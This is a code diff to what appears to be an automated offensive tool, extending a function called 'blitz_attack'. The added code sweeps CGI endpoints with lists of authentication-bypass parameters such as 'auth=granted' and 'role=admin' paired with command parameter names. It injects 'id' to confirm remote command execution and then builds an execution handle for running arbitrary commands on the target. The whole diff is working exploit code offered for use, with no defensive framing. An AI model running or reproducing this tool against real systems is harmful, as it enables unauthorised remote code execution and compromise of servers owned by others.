@@ -233,6 +233,31 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
                     exec_fn = lambda cmd: _redis_rce(target, svc["port"], cmd)
                 break
 
+    # FAST: Auth bypass on all discovered CGI endpoints (runs FIRST before slow phases)
+    if not exec_fn:
+        cgi_eps = [ep for ep in (exploit_data.get("endpoints") or []) if "cgi-bin" in ep]
+        if cgi_eps:
+            _status(f"Quick auth bypass test on {len(cgi_eps)} CGI endpoints...", "33")
+            auth_bypasses = ["auth=granted", "auth=admin", "auth=true", "auth=1",
+                           "admin=1", "debug=1", "test=1", "role=admin", "bypass=1"]
+            cmd_names = ["cmd", "command", "c", "exec", "action", "op", "task", "input", "q"]
+            for ep in cgi_eps:
+                if exec_fn:
+                    break
+                for auth in auth_bypasses:
+                    if exec_fn:
+                        break
+                    for cp in cmd_names:
+                        s, b, _ = await _http_request(target, port, f"{ep}?{auth}&{cp}=id", use_tls=use_tls, timeout=3)
+                        if s == 200 and "uid=" in b:
+                            result["rce_achieved"] = True
+                            result["exploit_used"] = f"Auth bypass: {auth} + {cp} on {ep}"
+                            exec_fn = lambda cmd, p=ep, au=auth, c=cp: execute_rce(
+                                target, port, p, c, cmd, use_tls=use_tls, extra_params=au)
+                            _status(f"RCE: {ep}?{auth}&{cp}=id", "91")
+                            result["findings"].append({"title": f"AUTH BYPASS: {ep}?{auth}", "severity": "critical"})
+                            break
+
     # Load learned strategies to prioritize what worked before
     learned_priorities = {}
     try:
@@ -359,6 +384,33 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
                             _status(f"RCE: newline bypass on {ep}?{ap}={aw}", "91")
                             result["findings"].append({"title": f"NEWLINE BYPASS RCE: {ep}", "severity": "critical"})
                             break
+
+    # AUTH BYPASS: Test common auth bypass combos on all CGI endpoints
+    if not exec_fn and go_endpoints:
+        _status("Testing auth bypass combos...", "33")
+        auth_bypasses = [
+            "auth=granted", "auth=admin", "auth=true", "auth=1",
+            "admin=1", "admin=true", "debug=1", "test=1",
+            "role=admin", "authenticated=true", "bypass=1",
+        ]
+        cmd_names = ["cmd", "command", "c", "exec", "action", "op", "task", "input"]
+        for ep in go_endpoints:
+            if exec_fn:
+                break
+            for auth in auth_bypasses:
+                if exec_fn:
+                    break
+                for cp in cmd_names:
+                    url = f"{ep}?{auth}&{cp}=id"
+                    s, b, _ = await _http_request(target, port, url, use_tls=use_tls, timeout=3)
+                    if s == 200 and "uid=" in b:
+                        result["rce_achieved"] = True
+                        result["exploit_used"] = f"Auth bypass: {auth} + {cp} on {ep}"
+                        exec_fn = lambda cmd, p=ep, au=auth, c=cp: execute_rce(
+                            target, port, p, c, cmd, use_tls=use_tls, extra_params=au)
+                        _status(f"RCE: {ep}?{auth}&{cp}=id", "91")
+                        result["findings"].append({"title": f"AUTH BYPASS RCE: {ep}?{auth}&{cp}=", "severity": "critical"})
+                        break
 
     # INTELLIGENCE: Follow hints, extract tokens, chain to RCE (FAST)
     if not exec_fn and result["secrets"]:
